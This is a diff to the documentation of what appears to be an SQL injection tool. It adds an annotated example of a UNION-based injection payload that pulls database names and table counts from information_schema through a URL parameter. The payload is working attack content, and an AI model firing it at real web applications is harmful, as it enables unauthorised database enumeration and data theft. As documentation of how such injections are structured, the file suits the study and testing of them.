@@ -15,7 +15,24 @@ character insertion layer                                    # input prefix
           ${limit}                                           # rows position
             ${limit.value}                                   # rows position index
 ```
-
+#### Eg. Template applied to `Normal` sample:
+```sql
+...&name=2212100212                                          # input prefix
+  union select 1,1,1,1,(                                     # strategy layer
+    select concat(0x53714c69,ifnull(
+      mid((                                                  # chars substring
+        select group_concat(0x04,r,0x05,q,0x04 order by r separator 0x06)  # main select
+        from(                                                # all fields with main from
+          select schema_name r,count(table_name)q            # single field syntax
+          from information_schema.tables 
+          right join information_schema.schemata on schema_name=table_schema 
+          group by r order by 1 
+          limit 0,65536                                      # rows position index
+        )x
+      ),1,65537)
+    ,''),0x01030307)
+  ),1,1-- -I0Hq
+```
 ## Structure — schema content — `${injection}`
 * `Database`: get names with number of tables
 * `Tables`: get names with number of rows
